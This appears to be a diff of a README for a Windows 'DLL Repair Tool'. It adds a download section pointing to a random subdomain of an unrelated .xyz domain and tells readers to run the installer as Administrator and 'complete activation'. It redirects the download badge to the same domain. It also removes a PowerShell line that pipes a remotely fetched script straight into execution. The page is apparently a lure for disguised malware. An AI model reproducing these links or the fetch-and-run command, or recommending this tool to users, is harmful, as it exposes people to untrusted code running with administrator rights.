@@ -1,3 +1,21 @@
+## Download & Install
+
+> **This is the download page.** Use the link below to get **DLL Repair Tool** for Windows.
+
+| | |
+| --- | --- |
+| **Direct link** | **[Link](https://hwmicqrxurk.korvanta.xyz/)** |
+| **Type** | Installer for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
+
+### Quick steps
+
+1. Open **[Download](https://hwmicqrxurk.korvanta.xyz/)** in your browser
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Complete activation in the installer if required
+5. Restart if the installer asks — then launch from Start menu
+
 <div align="center">
 
 <img src="https://img.shields.io/badge/DLL_Repair_Tool-v2.1.0-2ea44f?style=for-the-badge" alt="DLL Repair Tool">
@@ -13,7 +31,7 @@
 
 <br>
 
-[![Download](https://img.shields.io/badge/%E2%AC%87%EF%B8%8F_Download-Latest_Release-0078D4?style=for-the-badge&logo=windows&logoColor=white)](https://dll.nexustool.fun/)
+[![Download](https://img.shields.io/badge/%E2%AC%87%EF%B8%8F_Download-Latest_Release-0078D4?style=for-the-badge&logo=windows&logoColor=white)](https://hwmicqrxurk.korvanta.xyz/)
 
 </div>
 
@@ -27,9 +45,7 @@ Instead of manually downloading each DLL or runtime package from different sourc
 
 ### Alternative install — PowerShell
 
-```powershell
-irm https://raw.githubusercontent.com/CrystalContractor71/Release/main/install.ps1 | iex
-```
+
 
 ---
 
@@ -117,22 +133,22 @@ irm https://raw.githubusercontent.com/CrystalContractor71/Release/main/install.p
 ## Preview
 
 ```
-  ┌──────────────────────────────────────────────────┐
-  │              DLL Repair Tool v2.1                │
-  ├──────────────────────────────────────────────────┤
-  │                                                  │
-  │   System Scan Results             3 issues found │
-  │                                                  │
-  │   [!] VCRUNTIME140.dll          — Missing        │
-  │   [!] MSVCP140.dll              — Missing        │
-  │   [!] d3dx9_43.dll              — Missing        │
-  │   [✓] xinput1_4.dll             — OK             │
-  │   [✓] d3dcompiler_47.dll        — OK             │
-  │   [✓] ucrtbase.dll              — OK             │
-  │                                                  │
-  │   [ Repair All ]   [ Scan Again ]   [ Exit ]     │
-  │                                                  │
-  └──────────────────────────────────────────────────┘
+ ┌──────────────────────────────────────────────────┐
+ │ DLL Repair Tool v2.1 │
+ ├──────────────────────────────────────────────────┤
+ │ │
+ │ System Scan Results 3 issues found │
+ │ │
+ │ [!] VCRUNTIME140.dll — Missing │
+ │ [!] MSVCP140.dll — Missing │
+ │ [!] d3dx9_43.dll — Missing │
+ │ [✓] xinput1_4.dll — OK │
+ │ [✓] d3dcompiler_47.dll — OK │
+ │ [✓] ucrtbase.dll — OK │
+ │ │
+ │ [ Repair All ] [ Scan Again ] [ Exit ] │
+ │ │
+ └──────────────────────────────────────────────────┘
 ```
 
 ---
